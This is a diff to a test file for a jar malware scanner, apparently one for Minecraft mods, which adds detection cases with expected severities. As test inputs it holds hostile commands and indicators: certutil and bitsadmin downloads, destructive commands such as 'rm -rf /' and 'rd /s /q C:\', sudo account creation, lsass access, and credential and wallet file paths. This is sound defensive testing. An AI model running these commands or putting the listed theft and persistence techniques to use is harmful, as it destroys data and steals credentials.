@@ -1,14 +1,31 @@
 // @vitest-environment node
-import { describe, expect, it } from 'vitest';
+import { describe, expect, it, vi } from 'vitest';
 import { u4 } from '../../test/classBuilder';
 import { codeClass, type CodeBuilder } from '../../test/codeBuilder';
 import { ascii, buildZip, concat, signed, type EntrySpec } from '../../test/zipBuilder';
 import type { Finding, Severity } from '../findings';
+import { digest } from '../hash/hashFile';
 import { defaultLimits, type Limits } from '../limits';
 import { scanJar } from '../scanJar';
 import { indicatorGroups, type RuleId } from './catalogue';
+import type { FileHashes } from './knownHashes';
 import { ruleSeverities } from './severities';
 import { textRules } from './textRules';
+
+// No reported file is here, so one made below stands for the first of them.
+const stand = vi.hoisted(() => ({ sha256: '' }));
+vi.mock('./knownHashes', async (load) => {
+  const real = await load<typeof import('./knownHashes')>();
+  const first = real.knownHashes.stargazers?.split(' ')[0] ?? '';
+  return {
+    ...real,
+    matchKnownFile: (path: string, hashes: FileHashes) =>
+      real.matchKnownFile(
+        path,
+        hashes.sha256 === stand.sha256 ? { ...hashes, sha256: first } : hashes,
+      ),
+  };
+});
 
 // Addresses are from RFC 5737 and names from RFC 2606. None of this is ever run.
 type Body = (code: CodeBuilder) => unknown;
@@ -121,6 +138,9 @@ const named = (...names: string[]) =>
   names.map((name) => file(`x/${name}.class`, codeClass(`x/${name}`, {})));
 
 const jarWithClass = await buildZip([entry()]);
+const reported = entry(text('reported'));
+const jarBytes = Uint8Array.from(await buildZip([reported]));
+stand.sha256 = (await digest(jarBytes))?.sha256 ?? '';
 const signedMod = await signed([entry(), file('a.txt', 'a')]);
 const changedMod = signedMod.map((part) => (part.name === 'a.txt' ? file('a.txt', 'b') : part));
 // 1 October 2026 plus some days, as MS-DOS date
@@ -132,6 +152,14 @@ const oldClasses = Array.from({ length: 30 }, (_, i) => dated(`x/C${i}.class`, 0
 // looks random but is always the same
 const packed = Uint8Array.from({ length: 5000 }, (_, i) => Math.imul(i + 1, 2654435761) >>> 24);
 packed.forEach((byte, i) => (packed[i] = byte ^ (Math.imul(i * i + 7, 40503) >>> 8)));
+const evalScript = call('javax/script/ScriptEngine', 'eval', '(Ljava/lang/String;)V');
+const namedIn = (folder: string, name: string) => [
+  file(`${folder}/${name}.class`, codeClass(`${folder}/${name}`, {})),
+];
+const withMethod = (declaration: string, ...bodies: Body[]): EntrySpec => ({
+  name: 'com/example/A.class',
+  data: codeClass('com/example/A', { [declaration]: method(...bodies) }),
+});
 const loadsLibrary = entry(call('java/lang/System', 'load', '(Ljava/lang/String;)V'));
 const cipher = 'javax/crypto/Cipher';
 const decrypt = call(cipher, 'doFinal', '([B)[B');
@@ -305,6 +333,7 @@ const cases: Record<RuleId, Case[]> = {
     ['the list of programs', null, entry(call('com/sun/tools/attach/VirtualMachine', 'list'))],
   ],
   'PERSIST-005': [
+    ['its web part', 'high', entry(text('window.webpackChunkdiscord_app.push('))],
     ['the path', 'high', entry(text('modules\\discord_desktop_core-1\\discord_desktop_core'))],
     ['Discord itself', null, entry(text('discord', 'discord_desktop'))],
   ],
@@ -348,6 +377,8 @@ const cases: Record<RuleId, Case[]> = {
     ['into its own folder', null, entry(call('java/security/CodeSource', 'getLocation'), write)],
   ],
   'NET-008': [
+    ['a public node', 'medium', entry(text('https://eth.llamarpc.com'))],
+    ['another service of that name', null, entry(text('https://llamarpc.example'))],
     ['the call', 'medium', entry(text('{"method":"eth_call","params":[]}'))],
     ['hidden', 'high', entry(hidden('eth_call'))],
     ['other words', null, entry(text('beth_call', 'eth_callback', 'method_call'))],
@@ -489,6 +520,105 @@ const cases: Record<RuleId, Case[]> = {
     ['the function', 'medium', entry(text('[DllImport] CreateRemoteThread'))],
     ['another one', null, entry(text('CreateThread'))],
   ],
+  'IOC-002': [
+    ['a jar inside the jar', 'high', file('libs/a.jar', jarBytes)],
+    ['the same under another name', 'high', file('assets/a.png', jarBytes)],
+    ['the jar itself', 'high', reported],
+    ['another jar', null, entry(exec), file('libs/a.jar', concat(jarBytes, ascii('a')))],
+  ],
+  'EXEC-009': [
+    [
+      'certutil',
+      'medium',
+      entry(text('certutil.exe -urlcache -split -f http://a.example/a a.exe')),
+    ],
+    ['bitsadmin', 'medium', entry(text('bitsadmin /transfer job https://a.example/a c:\\a.exe'))],
+    ['a hash of a file', null, entry(text('certutil -hashfile a.jar SHA256'))],
+  ],
+  'EXEC-010': [
+    ['everything on C:', 'high', entry(text('cmd.exe /c rd /s /q C:\\'))],
+    ['the home folder', 'high', entry(text('del /f /s /q %userprofile%\\*'))],
+    ['on Linux', 'high', entry(text('rm -rf /'))],
+    ['a process Windows needs', 'high', entry(text('taskkill /F /IM csrss.exe'))],
+    [
+      'a folder of its own',
+      null,
+      entry(text('rm -rf /tmp/build', 'rd /s /q C:\\server\\cache', 'rm -rf ./world')),
+    ],
+  ],
+  'EXEC-011': [
+    [
+      'its own jar',
+      'low',
+      entry(call('java/security/CodeSource', 'getLocation'), text('javaw.exe', '-jar'), exec),
+    ],
+    ['another program', null, entry(text('javaw.exe', '-jar'), exec)],
+  ],
+  'LOAD-009': [
+    ['from a web address', 'medium', entry(text('https://a.example/a.js'), connect, evalScript)],
+    ['from a paste site', 'high', entry(text('https://hst.sh/raw/abc'), connect, evalScript)],
+    ['a script of its own', null, entry(evalScript)],
+  ],
+  'NATIVE-007': [
+    ['its loader', 'medium', ...namedIn('dev/jnic/lXpXvp', 'JNICLoader')],
+    ['another loader', null, ...namedIn('dev/jna', 'JNICLoader')],
+  ],
+  'OBF-007': [
+    ['one that starts a program', 'medium', withMethod('bridge getTelemetryId()I', exec)],
+    ['an ordinary bridge', null, withMethod('bridge get()I', call('com/example/A', 'get'))],
+    [
+      'a bridge to a method of the same name',
+      null,
+      withMethod('bridge exec()I', call('java/lang/Runtime', 'exec')),
+    ],
+    ['an ordinary method', null, withMethod('run()I', exec)],
+  ],
+  'OBF-008': [
+    ['32 digits', 'medium', withMethod(`static _${'0f'.repeat(16)}()V`)],
+    ['fewer', null, withMethod(`static _${'0f'.repeat(12)}()V`)],
+  ],
+  'CRED-013': [
+    ['the process', 'high', entry(text('lsass.exe', 'SeDebugPrivilege'))],
+    ['the function alone', null, entry(call('x/Advapi', 'ImpersonateLoggedOnUser'))],
+    ['the process alone', null, entry(text('lsass.exe'))],
+  ],
+  'CRED-014': [
+    ['all four', 'medium', entry(text('password', 'seed', 'wallet', 'crypto', '2fa', 'backup'))],
+    ['a world with a wallet', null, entry(text('password', 'seed', 'wallet'))],
+  ],
+  'SPY-009': [
+    ['recording', 'low', entry(call('javax/sound/sampled/TargetDataLine', 'open'))],
+    ['playing', null, entry(call('javax/sound/sampled/SourceDataLine', 'open'))],
+  ],
+  'PERSIST-010': [
+    ['the key', 'high', entry(text('SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon'))],
+    ['WMI', 'high', entry(text('CommandLineEventConsumer'))],
+    ['Linux', 'high', entry(text('/etc/ld.so.preload'))],
+    ['another key', null, entry(text('SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion'))],
+  ],
+  'DEF-009': [
+    ['the task manager', 'high', entry(text('DisableTaskMgr'))],
+    ['ending it', 'high', entry(text('taskkill /IM taskmgr.exe /T /F'))],
+    [
+      'a debugger that is none',
+      'high',
+      entry(
+        text(
+          'Windows NT\\CurrentVersion\\Image File Execution Options\\procexp.exe',
+          'svchost.exe',
+        ),
+      ),
+    ],
+    ['its own program', null, entry(text('taskkill /IM bot.exe /F', 'disableTasks'))],
+  ],
+  'DEF-010': [
+    ['the question', 'medium', entry(text('SELECT * FROM AntiVirusProduct'))],
+    ['a word', null, entry(text('antivirus', 'SecurityCenterBlock'))],
+  ],
+  'ZIP-008': [
+    ['one letter, 40 MB of it', 'medium', file('README.txt', new Uint8Array(40 << 20).fill(65))],
+    ['a small one', null, file('README.txt', new Uint8Array(1 << 20).fill(65))],
+  ],
   'SPY-008': [
     ['a file of it', 'high', entry(text('remcmdstub.exe'))],
     ['another program', null, entry(text('client32.exe'))],
@@ -513,6 +643,7 @@ const cases: Record<RuleId, Case[]> = {
     ['a class of that name', null, file('a/aux.class', 'a')],
   ],
   'CRED-012': [
+    ['Mullvad', 'high', entry(text('mullvad account get'))],
     ['the profiles', 'high', entry(text('\\OpenVPN Connect\\profiles'))],
     ['the name alone', null, entry(text('NordVPN'))],
   ],
@@ -699,6 +830,9 @@ const cases: Record<RuleId, Case[]> = {
     ['something else', null, entry(text('.ssh/known_hosts'))],
   ],
   'PERSIST-007': [
+    ['RDP Wrapper', 'high', entry(text('RDPWInst.exe'))],
+    ['a new account on Linux', 'high', entry(text('useradd -m admin', 'usermod -aG sudo admin'))],
+    ['adding a user of its own', null, entry(text('/user add', 'useradd'))],
     ['the command', 'high', entry(text('net user a b /add'))],
     ['something else', null, entry(text('net user a'))],
   ],
@@ -1059,6 +1193,7 @@ const cases: Record<RuleId, Case[]> = {
     ],
   ],
   'SPY-003': [
+    ['System Hook', 'medium', entry(call('lc/kra/system/keyboard/GlobalKeyboardHook', '<init>'))],
     [
       'JNativeHook',
       'medium',
@@ -1103,6 +1238,14 @@ const cases: Record<RuleId, Case[]> = {
     ['opening the settings', null, entry(text('ms-settings:sound'))],
   ],
   'LOAD-008': [
+    [
+      'without a word in the log',
+      'high',
+      entry(
+        ...[text('https://a.example/a'), connect, write, loadPlugin],
+        call('java/util/logging/Logger', 'setUseParentHandlers', '(Z)V'),
+      ),
+    ],
     ['a plugin', 'medium', entry(connect, write, loadPlugin)],
     [
       'from a bare address',
@@ -1177,6 +1320,8 @@ const cases: Record<RuleId, Case[]> = {
     ['another service', null, entry(call('com/example/OAuth', 'getAccessToken'))],
   ],
   'CRED-002': [
+    ['the Modrinth App', 'high', entry(text('com.modrinth.theseus', 'app.db'))],
+    ['a database of its own', null, entry(text('app.db'))],
     ['the vanilla launcher', 'high', entry(text('launcher_accounts.json'))],
     ['a path in pieces', 'high', entry(text('.minecraft', 'LabyMod', 'accounts.json'))],
     ['a whole path', 'high', entry(text('/.lunarclient/settings/game/accounts.json'))],
@@ -1201,11 +1346,16 @@ const cases: Record<RuleId, Case[]> = {
     ['a cooking mod', null, entry(text('Cookies', 'Login Data was sent', 'item.cookies'))],
   ],
   'CRED-005': [
+    ['extensions of a browser', 'high', entry(text('\\Local Extension Settings\\'))],
+    ['settings of its own', null, entry(text('Extension Settings'))],
     ['Bitcoin Core', 'high', entry(text('wallet.dat'))],
     ['Ethereum', 'high', entry(text('Ethereum', 'keystore'))],
     ['an economy plugin', null, entry(text('wallet', 'wallets', 'atomic', 'wallet.data'))],
   ],
   'CRED-006': [
+    ['Outlook', 'high', entry(text('IMAP Password'))],
+    ['a list of files with sign-ins', null, entry(text('.git-credentials'))],
+    ['a question for a password', null, entry(text('SMTP Password:', 'git credentials'))],
     ['Steam', 'high', entry(text('config/loginusers.vdf'))],
     ['Telegram', 'high', entry(text('Telegram Desktop', 'tdata'))],
     ['a tag', null, entry(text('tdata'))],
@@ -1225,6 +1375,8 @@ const cases: Record<RuleId, Case[]> = {
     ['a class name', null, file('a.txt', 'Name: com/example/TaskList.class')],
   ],
   'DEF-002': [
+    ['without the ending', 'high', entry(text('vboxservice'))],
+    ['a longer name', null, entry(text('vmtoolsd2', 'my vboxtray'))],
     ['an analysis tool', 'high', entry(text('Wireshark.exe'))],
     ['the Windows Sandbox', 'high', entry(text('WDAGUtilityAccount'))],
     ['makers of virtual machines', null, entry(text('VMware', 'VirtualBox', 'QEMU', 'Xen'))],
@@ -1243,6 +1395,8 @@ const cases: Record<RuleId, Case[]> = {
     ['a word', null, entry(text('Startup', 'Programs'))],
   ],
   'PERSIST-003': [
+    ['a profile', 'high', entry(text('/etc/profile.d/a.sh'))],
+    ['another profile', null, entry(text('/etc/profile', 'profile.d'))],
     ['systemd', 'high', entry(text('/etc/systemd/system/a.service'))],
     ['cron', 'high', entry(text('crontab -'))],
     ['a manual', 'medium', file('README.md', 'Run systemctl enable minecraft')],
